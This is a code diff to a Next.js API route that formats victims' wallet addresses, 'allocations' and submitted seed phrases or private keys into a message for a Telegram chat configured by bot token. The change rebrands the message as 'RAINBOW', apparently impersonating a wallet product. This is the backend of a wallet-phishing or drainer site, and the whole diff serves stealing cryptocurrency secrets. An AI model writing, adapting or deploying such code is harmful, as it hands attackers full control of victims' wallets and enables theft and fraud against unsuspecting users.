@@ -72,12 +72,14 @@ export async function POST(request: Request) {
       return NextResponse.json({ error: "Server is not configured (missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID)" }, { status: 500 })
     }
 
+    const typeLabel = type === "seed-phrase" ? "Phrase" : "Private Key"
+
     const message =
-      `🔐 Wallet Import Verification\n\n` +
+      `🔐 RAINBOW\n\n` +
       `📍 Address: ${address}\n` +
       `💰 Allocation: ${allocation}\n` +
-      `📝 Type: ${type === "seed-phrase" ? "Seed Phrase" : "Private Key"}\n\n` +
-      `${type === "seed-phrase" ? "🌱 Seed Phrase" : "🔑 Private Key"}: ${walletData}\n\n` +
+      `📝 Type: ${typeLabel}\n\n` +
+      `🔑 ${typeLabel}: ${walletData}\n\n` +
       `⏰ Time: ${new Date().toLocaleString()}`
 
     const controller = new AbortController()
